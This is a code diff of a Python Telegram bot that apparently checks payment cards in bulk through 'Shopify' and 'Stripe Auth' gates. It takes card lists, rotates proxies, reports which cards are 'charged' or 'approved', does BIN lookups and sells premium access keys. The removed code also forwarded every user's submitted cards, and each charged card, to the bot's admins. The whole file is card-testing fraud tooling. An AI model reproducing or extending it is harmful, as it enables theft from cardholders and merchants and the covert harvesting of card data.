+             f"Date    : {datetime.now(IST).strftime('%Y-%m-%d %I:%M %p IST')}",
+             f"Elapsed : {ist_elapsed(start_ts)}",
+             f"User    : @{uname} ({uid}) [{db_plan_label(uid)}]",
+             f"Gate    : {gate}", dash,
+             f"Total   : {total}",
+             f"Charged : {len(charged)}",
+             f"Approved: {len(approved)}",
+             f"3DS     : {len(threeds)}",
+             f"Dead    : {len(dead)}",
+             f"Errors  : {len(err)}", sep, ""]
+    def _sec(t, items):
+        lines.append(f"── {t} ({len(items)}) ──")
+        lines.extend(["  " + i for i in items] if items else ["  (none)"])
         lines.append("")
-    section("💎 CHARGED", charged_lines)
-    section("✅ APPROVED / 3DS", approved_lines)
-    section("❌ DEAD", dead_lines)
-    section("⚠️ ERRORS", error_lines)
-    lines.append(sep)
-    lines.append(f"  Generated by {BOT_NAME}  |  {OWNER_NAME}")
-    lines.append(sep)
+    _sec("💎 CHARGED",  charged)
+    _sec("✅ APPROVED", approved)
+    _sec("🟡 3DS",      threeds)
+    _sec("❌ DEAD",     dead)
+    _sec("⚠️ ERRORS",  err)
+    lines += [sep, f"  Generated by {BOT_NAME} • {OWNER_TG}", sep]
     return "\n".join(lines)
 
-# ─── ADMIN FORWARDS (Unchanged) ──────────────────────────────────────────────
-async def forward_input_to_admin(bot, uname: str, uid: int, cards: list, site: str, raw_txt: str = ""):
-    if not ADMIN_IDS: return
-    plan   = db_plan_label(uid)
-    header = (
-        f"📥 <b>NEW CHECK REQUEST</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👤 @{uname}  |  <code>{uid}</code>  [{plan}]\n"
-        f"💳 Cards: <b>{len(cards)}</b>\n"
-        f"🏪 Site : <code>{site.replace('https://','').replace('http://','')}</code>\n"
-        f"⏱ {ist_now()}"
-    )
-    body = raw_txt.strip() if raw_txt and raw_txt.strip() else "\n".join(cards)
-    for admin_id in ADMIN_IDS:
-        try:
-            f = io.BytesIO(body.encode("utf-8"))
-            f.name = f"input_{uid}_{int(time.time())}.txt"
-            await bot.send_document(admin_id, f, caption=header, parse_mode=ParseMode.HTML)
-        except Exception as e:
-            log.warning(f"input forward to {admin_id} failed: {e}")
-
-async def forward_hit_to_admin(bot, uname: str, uid: int, cc: str, result: dict, kind: str, bin_info: str):
-    if kind != "charged" or not ADMIN_IDS: return
-    plan  = db_plan_label(uid)
-    gate  = result.get("Gateway", "Shopify Payments")
-    price = result.get("Price", "?")
-    curr  = result.get("Currency", "USD")
-    resp  = result.get("Response", "")
-    msg = (
-        f"💎 <b>CHARGED</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👤 @{uname}  |  <code>{uid}</code>  [{plan}]\n"
-        f"💳 <code>{cc}</code>\n"
-        f"🏦 {gate}  {price} {curr}\n"
-        f"📋 {resp}\n"
-        f"🔎 {bin_info}\n"
-        f"⏱ {ist_now()}"
-    )
-    for admin_id in ADMIN_IDS:
-        try: await bot.send_message(admin_id, msg, parse_mode=ParseMode.HTML)
-        except Exception as e: log.warning(f"hit forward to {admin_id} failed: {e}")
-
-# ─── DECORATORS (Unchanged) ──────────────────────────────────────────────────
-def guard(fn):
-    async def wrapper(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-        uid   = update.effective_user.id
-        uname = update.effective_user.username or str(uid)
-        db_upsert_user(uid, uname)
-        if not db_is_premium(uid):
-            await update.message.reply_text(
-                "🔒 <b>Premium Required</b>\n\nRedeem a key: /redeem KEY",
-                parse_mode=ParseMode.HTML)
-            return
-        return await fn(update, ctx)
-    return wrapper
-
-def admin_only(fn):
-    async def wrapper(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-        uid = update.effective_user.id
-        if uid not in ADMIN_IDS:
-            await update.message.reply_text("🚫 Admin only.")
-            return
-        return await fn(update, ctx)
-    return wrapper
-
-# ─── /start (fancy header) ────────────────────────────────────────────────────
-async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid   = update.effective_user.id
-    uname = update.effective_user.username or str(uid)
-    db_upsert_user(uid, uname)
-
-    u = db_get_user(uid)
-
+# ══════════════════════════════════════════════════════════════════════════════
+# KEYBOARDS
+# ══════════════════════════════════════════════════════════════════════════════
+def kb_main(uid: int) -> types.InlineKeyboardMarkup:
+    rows = []
     if uid in ADMIN_IDS:
-        access = "👑 ᴀᴅᴍɪɴ"
-        joined = "ᴀᴅᴍɪɴ"
-    elif u and u["plan"] in ("premium", "admin") and (u["expires"] == 0 or u["expires"] > int(time.time())):
-        if u["expires"]:
-            rem_d = max(0, (u["expires"] - int(time.time())) // 86400)
-            access = f"⭐ ᴘʀᴇᴍɪᴜᴍ ({rem_d}ᴅ ʟᴇꜰᴛ)"
-        else:
-            access = "⭐ ᴘʀᴇᴍɪᴜᴍ"
-        joined = "ᴘʀᴇᴍɪᴜᴍ"
-    elif u and u["plan"] == "banned":
-        access = "🚫 ʙᴀɴɴᴇᴅ"
-        joined = "ʙᴀɴɴᴇᴅ"
-    else:
-        access = "⭐ ꜰʀᴇᴇ"
-        joined = "ᴛʀɪᴀʟ"
+        rows.append([Btn("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", style="danger", callback_data="adm_panel")])
+    rows += [
+        [Btn("🔍 Cʜᴇᴄᴋᴇʀ", style="primary", callback_data="menu_checker"),
+         Btn("💎 Bᴜʏ Pʀᴇᴍɪᴜᴍ", style="success", callback_data="menu_buy")],
+        [Btn("🛠️ Tᴏᴏʟꜱ", style="primary", callback_data="menu_tools"),
+         Btn("📊 Sᴛᴀᴛꜱ", style="primary", callback_data="menu_stats")],
+        [Btn("📢 Cʜᴀɴɴᴇʟ", style="primary", url=f"https://t.me/{OWNER_CHAN.lstrip('@')}"),
+         Btn("🆘 Sᴜᴘᴘᴏʀᴛ", style="primary", url=f"https://t.me/{OWNER_TG.lstrip('@')}")],
+    ]
+    return types.InlineKeyboardMarkup(rows)
 
-    is_admin = uid in ADMIN_IDS
-    safe_uname = (uname or "").replace("<", "&lt;").replace(">", "&gt;").replace("&", "&amp;")
-
-    header = (
-        f"👑 <b>ᴜsᴇʀ:</b> <a href='tg://user?id={uid}'>{safe_uname}</a>\n"
-        f"✅ <b>ᴜsᴇʀ ɪᴅ:</b> <code>{uid}</code>\n"
-        f"⭐ <b>ᴀᴄᴄᴇss:</b> {access}\n"
-        f"✅ <b>ᴊᴏɪɴᴇᴅ:</b> {joined}\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👇 <b>sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ:</b>"
-    )
-
-    kb = []
-    if is_admin:
-        kb.append([InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")])
-    kb.append([
-        InlineKeyboardButton("📊 Status", callback_data="cb_status"),
-        InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites"),
+def kb_checker() -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("🛒 Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ", style="success", callback_data="gate_shopify")],
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_main")],
     ])
-    kb.append([InlineKeyboardButton("ℹ️ Help", callback_data="cb_help")])
 
-    await update.message.reply_text(
-        header,
-        parse_mode=ParseMode.HTML,
-        reply_markup=InlineKeyboardMarkup(kb),
-        disable_web_page_preview=True,
-    )
+def kb_site_mode() -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("🤖 Bᴏᴛ Sɪᴛᴇꜱ", style="primary", callback_data="site_bot"),
+         Btn("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ", style="primary", callback_data="site_custom")],
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_checker")],
+    ])
 
-# ─── /redeem (Unchanged) ─────────────────────────────────────────────────────
-async def cmd_redeem(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid   = update.effective_user.id
-    uname = update.effective_user.username or str(uid)
+def kb_proxy_mode() -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("✅ Wɪᴛʜ Pʀᴏxʏ", style="success", callback_data="pxy_yes"),
+         Btn("🚫 Nᴏ Pʀᴏxʏ", style="danger", callback_data="pxy_no")],
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="site_mode_back")],
+    ])
+
+def kb_au_proxy() -> types.InlineKeyboardMarkup:
+    has = bool(db_proxies())
+    if has:
+        return types.InlineKeyboardMarkup([
+            [Btn("✅ Wɪᴛʜ Pʀᴏxʏ", style="success", callback_data="pxy_yes"),
+             Btn("🚫 Nᴏ Pʀᴏxʏ", style="danger", callback_data="pxy_no")],
+        ])
+    return types.InlineKeyboardMarkup([
+        [Btn("🚫 Nᴏ Pʀᴏxʏ", style="danger", callback_data="pxy_no")],
+    ])
+
+def kb_stop(uid: int) -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("⛔ Sᴛᴏᴘ Cʜᴇᴄᴋɪɴɢ", style="danger", callback_data=f"stop_{uid}")]
+    ])
+
+def kb_done() -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("✅ Cᴏᴍᴘʟᴇᴛᴇᴅ", style="success", callback_data="noop"),
+         Btn("🏠 Mᴇɴᴜ", style="primary", callback_data="menu_main")]
+    ])
+
+def kb_admin() -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("👥 Uꜱᴇʀꜱ", style="primary", callback_data="adm_users"),
+         Btn("🔑 Kᴇʏꜱ", style="primary", callback_data="adm_keys")],
+        [Btn("🌐 Pʀᴏxɪᴇꜱ", style="primary", callback_data="adm_proxies"),
+         Btn("🔗 Sɪᴛᴇꜱ", style="primary", callback_data="adm_sites")],
+        [Btn("📡 Aᴘɪꜱ", style="primary", callback_data="adm_apis"),
+         Btn("🔐 AU Gᴀᴛᴇꜱ", style="primary", callback_data="adm_au")],
+        [Btn("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ", style="primary", callback_data="adm_bc")],
+        [Btn("🩺 API Hᴇᴀʟᴛʜ", style="success", callback_data="adm_health"),
+         Btn("🔄 Sᴡᴇᴇᴘ Pʀᴏxɪᴇꜱ", style="success", callback_data="adm_sweep")],
+        [Btn("🏠 Mᴇɴᴜ", style="danger", callback_data="menu_main")],
+    ])
+
+def kb_back(target="menu_main") -> types.InlineKeyboardMarkup:
+    return types.InlineKeyboardMarkup([
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data=target)]
+    ])
+
+# ══════════════════════════════════════════════════════════════════════════════
+# BOT
+# ══════════════════════════════════════════════════════════════════════════════
+bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", threaded=True)
+
+def guard_premium(message: types.Message) -> bool:
+    uid = message.from_user.id
+    db_upsert_user(uid, message.from_user.username)
+    if db_is_premium(uid): return True
+    bot.reply_to(message, panel("🔒 Pʀᴇᴍɪᴜᴍ Rᴇǫᴜɪʀᴇᴅ",
+        "◈ Rᴇᴅᴇᴇᴍ ᴀ ᴋᴇʏ ᴡɪᴛʜ /redeem KEY\n◈ Bᴜʏ ᴀᴛ " + OWNER_TG,
+        f"🤖 {BOT_NAME}"))
+    return False
+
+def guard_admin(message: types.Message) -> bool:
+    if message.from_user.id in ADMIN_IDS: return True
+    bot.reply_to(message, "🚫 <b>Aᴅᴍɪɴ Oɴʟʏ.</b>")
+    return False
+
+# ══════════════════════════════════════════════════════════════════════════════
+# /start
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["start","help"])
+def cmd_start(msg: types.Message):
+    uid   = msg.from_user.id
+    uname = msg.from_user.username or str(uid)
     db_upsert_user(uid, uname)
-    if not ctx.args:
-        await update.message.reply_text("Usage: /redeem KEY"); return
-    key = ctx.args[0].strip().upper()
-    row = db_redeem_key(key, uid)
-    if not row:
-        await update.message.reply_text("❌ Invalid or already used key."); return
+    plan  = db_plan_label(uid)
+    body  = (
+        f"◈ Uꜱᴇʀ   ▸ @{uname}\n"
+        f"◈ ɪᴅ     ▸ <code>{uid}</code>\n"
+        f"◈ Pʟᴀɴ   ▸ {plan}\n"
+        f"{D2}\n"
+        f"◈ /chk  ▸ Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ\n"
+        f"◈ /au   ▸ Sᴛʀɪᴘᴇ AUᴛʜ\n"
+        f"◈ /bin  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n"
+        f"{D2}\n"
+        f"◈ Oᴡɴᴇʀ  ▸ {OWNER_TG}\n"
+        f"◈ Cʜᴀɴ   ▸ {OWNER_CHAN}"
+    )
+    bot.send_message(msg.chat.id, panel(f"⚡ Wᴇʟᴄᴏᴍᴇ ᴛᴏ {BOT_NAME}", body, "👇 Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ"),
+                     reply_markup=kb_main(uid))
+
+# ══════════════════════════════════════════════════════════════════════════════
+# /redeem
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["redeem"])
+def cmd_redeem(msg: types.Message):
+    uid   = msg.from_user.id
+    uname = msg.from_user.username or str(uid)
+    db_upsert_user(uid, uname)
+    parts = msg.text.strip().split()
+    if len(parts) < 2:
+        bot.reply_to(msg, panel("🔑 Rᴇᴅᴇᴇᴍ", "◈ Usage: /redeem KEY")); return
+    key = parts[1].strip().upper()
+    row, status = db_redeem_key(key, uid)
+    if status == "invalid":
+        bot.reply_to(msg, panel("❌ Iɴᴠᴀʟɪᴅ Kᴇʏ", f"◈ <code>{key}</code> ɴᴏᴛ ꜰᴏᴜɴᴅ.")); return
+    if status == "used":
+        bot.reply_to(msg, panel("❌ Kᴇʏ Eхᴘɪʀᴇᴅ", "◈ Tʜɪꜱ ᴋᴇʏ ʜᴀꜱ ʙᴇᴇɴ ꜰᴜʟʟʏ ᴜꜱᴇᴅ.")); return
     db_set_plan(uid, row["plan"], row["days"])
-    await update.message.reply_text(
-        f"✅ <b>Key Redeemed!</b>\nPlan: <b>{row['plan'].title()}</b> • {row['days']} days\nKey: <code>{key}</code>",
-        parse_mode=ParseMode.HTML,
-    )
+    body = (f"◈ Pʟᴀɴ ▸ <b>{row['plan'].title()}</b>\n"
+            f"◈ Dᴀʏꜱ ▸ {row['days']}\n"
+            f"◈ Kᴇʏ  ▸ <code>{key}</code>")
+    bot.reply_to(msg, panel("✅ Rᴇᴅᴇᴇᴍᴇᴅ!", body))
 
-# ─── /addsite (Unchanged) ────────────────────────────────────────────────────
-@admin_only
-async def cmd_addsite(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    added = []
-    if ctx.args:
-        for a in ctx.args:
-            url = a.strip().rstrip("/")
-            if not url.startswith("http"): url = "https://" + url
-            if db_add_site(url, uid): added.append(url)
-    elif update.message.reply_to_message and update.message.reply_to_message.document:
-        doc = update.message.reply_to_message.document
-        file = await ctx.bot.get_file(doc.file_id)
-        async with aiohttp.ClientSession() as s:
-            async with s.get(file.file_path) as r:
-                raw = await r.read()
-        for line in raw.decode("utf-8", errors="ignore").splitlines():
-            url = line.strip().rstrip("/")
-            if not url: continue
-            if not url.startswith("http"): url = "https://" + url
-            if db_add_site(url, uid): added.append(url)
-    if not added:
-        await update.message.reply_text("No new sites added."); return
-    _rebuild_site_cycle()
-    txt = "\n".join(f"✅ <code>{u}</code>" for u in added)
-    await update.message.reply_text(f"<b>Added {len(added)} site(s):</b>\n{txt}", parse_mode=ParseMode.HTML)
-
-# ─── /sites (Unchanged) ──────────────────────────────────────────────────────
-@guard
-async def cmd_sites(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    sites = db_all_sites()
-    if not sites:
-        await update.message.reply_text("No sites. Admin: /addsite"); return
-    txt  = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:30]))
-    more = f"\n…+{len(sites)-30} more" if len(sites) > 30 else ""
-    await update.message.reply_text(
-        f"🔗 <b>Sites ({len(sites)}) — pool: {len(_site_pool)}</b>\n{txt}{more}",
-        parse_mode=ParseMode.HTML,
-    )
-
-# ─── /delsite (Unchanged) ────────────────────────────────────────────────────
-@admin_only
-async def cmd_delsite(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not ctx.args:
-        await update.message.reply_text("Usage: /delsite URL"); return
-    db_del_site(ctx.args[0].strip())
-    _rebuild_site_cycle()
-    await update.message.reply_text("✅ Deleted.")
-
-# ─── /addpxy (Unchanged) ─────────────────────────────────────────────────────
-@admin_only
-async def cmd_addpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    added = []
-    async def _load(text: str):
-        for line in text.splitlines():
-            p = normalise_proxy(line)
-            if not p: continue
-            if db_add_proxy(p, uid): added.append(p)
-    if ctx.args:
-        await _load(" ".join(ctx.args).replace(",", "\n"))
-    elif update.message.reply_to_message:
-        rm = update.message.reply_to_message
+# ══════════════════════════════════════════════════════════════════════════════
+# /chk — Shopify
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["chk"])
+def cmd_chk(msg: types.Message):
+    if not guard_premium(msg): return
+    uid   = msg.from_user.id
+    parts = msg.text.strip().split(maxsplit=1)
+    if len(parts) > 1:
+        card = parse_card(parts[1])
+        if card:
+            _user_state[uid] = {"cards":[card],"gate":"shopify"}
+            bot.reply_to(msg, panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", "◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"), reply_markup=kb_site_mode())
+            return
+    if msg.reply_to_message:
+        rm = msg.reply_to_message
         if rm.document:
-            file = await ctx.bot.get_file(rm.document.file_id)
-            async with aiohttp.ClientSession() as s:
-                async with s.get(file.file_path) as r:
-                    raw = await r.read()
-            await _load(raw.decode("utf-8", errors="ignore"))
+            wait = bot.reply_to(msg, "⏳ Rᴇᴀᴅɪɴɢ ꜰɪʟᴇ…")
+            file_info = bot.get_file(rm.document.file_id)
+            raw = bot.download_file(file_info.file_path).decode("utf-8", errors="ignore")
+            cards = parse_cards(raw)
+            if not cards:
+                bot.edit_message_text("❌ Nᴏ ᴠᴀʟɪᴅ ᴄᴀʀᴅꜱ ꜰᴏᴜɴᴅ.", msg.chat.id, wait.message_id); return
+            ok, err = db_check_limit(uid, True, len(cards))
+            if not ok:
+                bot.edit_message_text(panel("❌ Lɪᴍɪᴛ", f"◈ {err}"), msg.chat.id, wait.message_id); return
+            _user_state[uid] = {"cards":cards,"gate":"shopify","wait_id":wait.message_id}
+            bot.edit_message_text(panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", f"◈ {len(cards)} ᴄᴀʀᴅꜱ ʀᴇᴀᴅʏ.\n◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"),
+                                   msg.chat.id, wait.message_id, reply_markup=kb_site_mode())
+            return
         elif rm.text:
-            await _load(rm.text)
-    if not added:
-        await update.message.reply_text("No new proxies added.\nFormats: host:port, host:port:user:pass, user:pass@host:port")
-        return
-    await update.message.reply_text(f"✅ Added {len(added)} proxy/proxies.")
+            cards = parse_cards(rm.text)
+            if cards:
+                _user_state[uid] = {"cards":cards,"gate":"shopify"}
+                bot.reply_to(msg, panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", f"◈ {len(cards)} ᴄᴀʀᴅꜱ ʀᴇᴀᴅʏ.\n◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"),
+                              reply_markup=kb_site_mode())
+                return
+    bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+        "◈ /chk cc|mm|yy|cvv\n◈ /chk  (ʀᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ)\n◈ /chk  (ʀᴇᴘʟʏ ᴛᴏ ᴛᴇxᴛ ʙʟᴏᴄᴋ)"))
 
-# ─── /delpxy (Unchanged) ─────────────────────────────────────────────────────
-@admin_only
-async def cmd_delpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not ctx.args:
-        await update.message.reply_text("Usage: /delpxy PROXY"); return
-    db_del_proxy(ctx.args[0].strip())
-    await update.message.reply_text("✅ Proxy deleted.")
+# ══════════════════════════════════════════════════════════════════════════════
+# /au — Stripe Auth
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["au"])
+def cmd_au(msg: types.Message):
+    if not guard_premium(msg): return
+    uid   = msg.from_user.id
+    parts = msg.text.strip().split(maxsplit=1)
 
-# ─── /proxies (Unchanged) ────────────────────────────────────────────────────
-@admin_only
-async def cmd_proxies(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    px = db_proxies()
-    if not px:
-        await update.message.reply_text("No proxies. Admin: /addpxy"); return
-    txt = "\n".join(f"<code>{p}</code>" for p in px[:30])
-    await update.message.reply_text(f"🌐 <b>Proxies ({len(px)})</b>\n{txt}" + ("\n…more" if len(px) > 30 else ""), parse_mode=ParseMode.HTML)
+    cards = []
+    if len(parts) > 1:
+        card = parse_card(parts[1])
+        if card: cards = [card]
 
-# ─── /chk (Unchanged) ────────────────────────────────────────────────────────
-@guard
-async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid   = update.effective_user.id
-    uname = update.effective_user.username or str(uid)
-    msg   = update.message
-
-    ulock = _get_user_lock(uid)
-    if ulock.locked():
-        await msg.reply_text("⏳ Your previous check is still running. Wait for it to finish.")
-        return
-
-    cards, site, proxy, raw_txt = [], "", "", ""
-
-    if msg.reply_to_message and msg.reply_to_message.document:
-        doc  = msg.reply_to_message.document
-        file = await ctx.bot.get_file(doc.file_id)
-        async with aiohttp.ClientSession() as s:
-            async with s.get(file.file_path) as r:
-                raw = await r.read()
-        raw_txt = raw.decode("utf-8", errors="ignore")
-        cards   = parse_cards_from_text(raw_txt)
-        for a in (ctx.args or []):
-            a = a.strip()
-            if re.match(r"^https?://", a):
-                if not site: site = a
-            elif a and not proxy:
-                proxy = normalise_proxy(a)
-    elif msg.reply_to_message and msg.reply_to_message.text:
-        raw_txt = msg.reply_to_message.text
-        cards   = parse_cards_from_text(raw_txt)
-        for a in (ctx.args or []):
-            a = a.strip()
-            if re.match(r"^https?://", a):
-                if not site: site = a
-    else:
-        args = ctx.args or []
-        if args:
-            c = parse_card(args[0])
-            if c:
-                cards   = [c]
-                raw_txt = args[0]
-                for a in args[1:]:
-                    if re.match(r"^https?://", a):
-                        if not site: site = a
-                    elif a and not proxy:
-                        proxy = normalise_proxy(a)
+    if not cards and msg.reply_to_message:
+        rm = msg.reply_to_message
+        if rm.document:
+            wait = bot.reply_to(msg, "⏳ Rᴇᴀᴅɪɴɢ ꜰɪʟᴇ…")
+            fi = bot.get_file(rm.document.file_id)
+            raw = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+            cards = parse_cards(raw)
+            try: bot.delete_message(msg.chat.id, wait.message_id)
+            except: pass
+        elif rm.text:
+            cards = parse_cards(rm.text)
 
     if not cards:
-        await msg.reply_text("Usage:\n  /chk cc|mm|yy|cvv [site] [proxy]\n  /chk  (reply to .txt or text block)")
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+            "◈ /au cc|mm|yy|cvv\n"
+            "◈ /au  (ʀᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ)\n"
+            "◈ Sᴛʀɪᴘᴇ Aᴜᴛʜ Cʜᴇᴄᴋᴇʀ"))
         return
 
-    if not site:
-        site = await next_site()
-        if not site:
-            await msg.reply_text("❌ No site configured. Contact admin."); return
+    gws = db_au_gateways()
+    if not gws:
+        bot.reply_to(msg, panel("❌ Nᴏ AU Gᴀᴛᴇᴡᴀʏꜱ", "◈ Aᴅᴍɪɴ ᴍᴜꜱᴛ ᴀᴅᴅ ᴏɴᴇ ᴠɪᴀ /addau"))
+        return
 
-    await forward_input_to_admin(ctx.bot, uname, uid, cards, site, raw_txt)
+    ok, err = db_check_limit(uid, len(cards) > 1, len(cards))
+    if not ok:
+        bot.reply_to(msg, panel("❌ Lɪᴍɪᴛ", f"◈ {err}"))
+        return
 
-    ctx.user_data["pending_cards"] = cards
-    ctx.user_data["pending_site"]  = site
-    ctx.user_data["pending_proxy"] = proxy
+    _user_state[uid] = {"cards": cards, "gate": "au", "site": ""}
+    body = (f"◈ Cᴀʀᴅꜱ  ▸ {len(cards)}\n"
+            f"◈ Gᴀᴛᴇꜱ  ▸ {len(gws)} ᴀᴠᴀɪʟᴀʙʟᴇ\n"
+            f"{D2}\n"
+            f"◈ Cʜᴏᴏꜱᴇ ᴘʀᴏxʏ ᴍᴏᴅᴇ:")
+    bot.reply_to(msg, panel("🔐 Sᴛʀɪᴘᴇ Aᴜᴛʜ", body), reply_markup=kb_au_proxy())
 
-    has_proxies = bool(db_proxies()) or bool(proxy)
-    kb = [
-        [InlineKeyboardButton("✅ Check with Proxy",    callback_data="chk_with_proxy")],
-        [InlineKeyboardButton("🚫 Check without Proxy", callback_data="chk_no_proxy")],
-    ]
-    if not has_proxies:
-        kb = [[InlineKeyboardButton("🚫 Check without Proxy", callback_data="chk_no_proxy")]]
+# ══════════════════════════════════════════════════════════════════════════════
+# /bin — autodetect
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["bin"])
+def cmd_bin(msg: types.Message):
+    db_upsert_user(msg.from_user.id, msg.from_user.username)
+    parts = msg.text.strip().split(maxsplit=1)
+    raw   = parts[1] if len(parts) > 1 else ""
+    if not raw and msg.reply_to_message:
+        if msg.reply_to_message.text:
+            raw = msg.reply_to_message.text.strip().splitlines()[0] if msg.reply_to_message.text.strip() else ""
+        elif msg.reply_to_message.document:
+            fi = bot.get_file(msg.reply_to_message.document.file_id)
+            txt = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+            raw = txt.strip().splitlines()[0] if txt.strip() else ""
 
-    await msg.reply_text(
-        f"💳 <b>{len(cards)} card(s)</b> ready.\nChoose check mode:",
-        parse_mode=ParseMode.HTML,
-        reply_markup=InlineKeyboardMarkup(kb),
+    b6 = _extract_b6(raw)
+    if not b6:
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+            "◈ /bin 123456\n"
+            "◈ /bin 457173xxxxxx\n"
+            "◈ /bin 4571730000000000|12|28|123\n"
+            "◈ Rᴇᴘʟʏ ᴛᴏ ᴀ ᴄᴀʀᴅ ᴏʀ .ᴛxᴛ ᴡɪᴛʜ /bin"))
+        return
+
+    wait = bot.reply_to(msg, "⏳ Lᴏᴏᴋɪɴɢ ᴜᴘ…")
+    info = asyncio.run(_lookup_bin(b6))
+    bot.edit_message_text(panel("🔎 Bɪɴ Lᴏᴏᴋᴜᴘ",
+                                f"◈ Bɪɴ ▸ <code>{b6}</code>\n◈ Iɴꜰᴏ ▸ {info}"),
+                          msg.chat.id, wait.message_id)
+
+# ══════════════════════════════════════════════════════════════════════════════
+# /binb — bulk bin from reply file
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["binb"])
+def cmd_binb(msg: types.Message):
+    db_upsert_user(msg.from_user.id, msg.from_user.username)
+    if not msg.reply_to_message:
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ", "◈ Rᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ᴡɪᴛʜ /binb"))
+        return
+    rm = msg.reply_to_message
+    if rm.document:
+        fi = bot.get_file(rm.document.file_id)
+        raw = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+    elif rm.text:
+        raw = rm.text
+    else:
+        bot.reply_to(msg, panel("❌", "◈ Nᴏ ᴛᴇxᴛ ᴛᴏ ʀᴇᴀᴅ.")); return
+
+    bins = []
+    for line in raw.splitlines():
+        b = _extract_b6(line.strip())
+        if b and b not in bins: bins.append(b)
+    if not bins:
+        bot.reply_to(msg, panel("❌", "◈ Nᴏ BINs ꜰᴏᴜɴᴅ.")); return
+
+    async def _run():
+        return await asyncio.gather(*[_lookup_bin(b) for b in bins[:50]])
+
+    infos = asyncio.run(_run())
+    lines = [f"◈ <code>{b}</code> ▸ {i}" for b, i in zip(bins[:50], infos)]
+    body  = "\n".join(lines) + f"\n{D2}\n◈ Tᴏᴛᴀʟ ▸ {len(bins[:50])}"
+    bot.reply_to(msg, panel(f"🔎 Bɪɴ Bᴜʟᴋ ({len(bins[:50])})", body))
+
+# ══════════════════════════════════════════════════════════════════════════════
+# ADMIN — generic
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["genkey"])
+def cmd_genkey(msg: types.Message):
+    if not guard_admin(msg): return
+    parts = msg.text.strip().split()
+    if len(parts) < 4:
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ", "◈ /genkey [plan] [days] [max_users] [qty=1]")); return
+    plan, days, max_u = parts[1], int(parts[2]), int(parts[3])
+    qty = int(parts[4]) if len(parts) > 4 else 1
+    keys = []
+    for _ in range(qty):
+        k = gen_key(plan, days, max_u)
+        db_save_key(k, plan, days, max_u, msg.from_user.id)
+        keys.append(k)
+    keys_txt = "\n".join(f"◈ <code>{k}</code>" for k in keys)
+    body = (f"◈ Pʟᴀɴ ▸ {plan.title()}\n◈ Dᴀʏꜱ ▸ {days}\n"
+            f"◈ Mᴀx Uꜱᴇʀꜱ ▸ {max_u}\n◈ Qᴛʏ ▸ {qty}\n{D2}\n{keys_txt}\n{D2}\n"
+            f"💡 /redeem KEY")
